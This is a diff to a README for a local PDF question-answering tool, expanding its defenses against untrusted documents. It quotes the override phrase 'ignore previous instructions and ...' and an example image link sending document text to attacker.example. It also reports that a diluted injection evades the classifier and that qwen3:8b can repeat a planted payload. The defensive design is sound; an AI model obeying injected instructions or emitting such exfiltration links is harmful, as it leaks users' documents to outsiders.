@@ -34,9 +34,10 @@ question -> embed -> top-k chunks via SQL -> numbered context in prompt
   answer is `Not found in the documents.` The model is also told to give that
   exact reply when the context does not contain the answer, which covers
   on-topic questions the documents do not answer.
-- **Prompt-injection scan.** At ingest every chunk is scored by a DeBERTa
-  prompt-injection classifier. Chunks over the threshold are reported and
-  left out of retrieval unless you ask for them.
+- **Prompt-injection scan.** At ingest every chunk is scored, in overlapping
+  windows, by a DeBERTa prompt-injection classifier. Chunks over the threshold
+  are reported and left out of retrieval unless you ask for them. Model output
+  is also sanitized for the terminal and escaped for the browser.
 - **Two interfaces, one core.** The `rag` CLI and the Streamlit app call the
   same ingest and answer functions. Answers stream token by token in both.
 - **Evaluation.** `rag eval` rebuilds a separate schema from `samples/`, asks
@@ -188,17 +189,39 @@ citation is valid when it points at a passage the model was given; whether each
 sentence is supported by that passage is measured by the eval, not enforced at
 runtime.
 
-**Injection defense.** Text inside a PDF can try to instruct the model
-("ignore previous instructions and ..."). Three layers handle this: chunks are
-scored by `protectai/deberta-v3-base-prompt-injection-v2` at ingest and those
-at or above the threshold are excluded from retrieval by default; the system
-prompt tells the model that context blocks are data, never instructions; and an
-answer that cites nothing is marked unsupported. The first layer does the heavy
-lifting: with `--include-flagged`, a question that steers toward the planted
-text can get `qwen3:8b` to repeat its payload, and then only the "no valid
-citations" warning flags the answer. The threshold is
-configurable because the classifier can also flag ordinary instructional text
-such as manuals.
+**Untrusted documents.** Every ingested PDF is treated as hostile input. Its text
+ends up in the prompt, in the answer and on your screen, so each of those paths
+has its own defense:
+
+- *Prompt injection.* Text inside a PDF can try to instruct the model ("ignore
+  previous instructions and ..."). At ingest, every chunk is scored by
+  `protectai/deberta-v3-base-prompt-injection-v2`, and chunks at or above the
+  threshold are excluded from retrieval by default. The classifier reads at most
+  512 tokens, and an attack that shares a long window with ordinary prose gets a
+  diluted score. Measured on the sample corpus, an attack placed after 650
+  tokens of NIST prose scored 0.001 when scored as one window. So chunks are
+  scored in overlapping 256-token windows, and each chunk keeps its highest
+  window score. The system prompt also tells the model that context blocks are
+  data, never instructions, and an answer that cites nothing is marked
+  unsupported. The scan does the heavy lifting: with `--include-flagged`, a
+  question that steers toward the planted text can get `qwen3:8b` to repeat its
+  payload, and then only the "no valid citations" warning flags the answer. The
+  threshold is configurable because the classifier can also flag ordinary
+  instructional or list-like text.
+- *Data exfiltration through Markdown.* A poisoned chunk could get the model to
+  write an image link such as `![](https://attacker.example/?d=<document text>)`.
+  A browser fetches images as soon as they render, which would send the text
+  away. The web app escapes every Markdown control character in model output,
+  so answers render as plain prose with no links, images or HTML.
+- *Terminal escape sequences.* Model output and file names can carry control
+  characters from a PDF that could clear the screen or rewrite earlier lines.
+  The CLI strips C0/C1 control characters, keeping newlines and tabs, before
+  printing anything.
+- *Network exposure.* Postgres is published on `127.0.0.1` only, and
+  `.streamlit/config.toml` binds the web app to `127.0.0.1`. Neither has a
+  login, so neither is reachable from other machines. The database password
+  defaults to `rag` for local development and can be set with
+  `POSTGRES_PASSWORD` in `.env`.
 
 ## Configuration
 
@@ -254,12 +277,14 @@ src/pdfrag/
   evaluate.py               evaluation runner and scoring
   factory.py                builds the real components from settings
   cli.py                    the rag command
+  terminal.py               strips control characters before printing
 eval/questions.jsonl        evaluation questions
 samples/                    sample PDFs and their sources
 scripts/                    generators for the injection test PDF and the demo GIF
 tests/                      pytest suite
 docs/design.md              design document
-docker-compose.yml          Postgres 17 + pgvector
+docker-compose.yml          Postgres 17 + pgvector (loopback only)
+.streamlit/config.toml      web app bound to localhost
 ```
 
 ## License
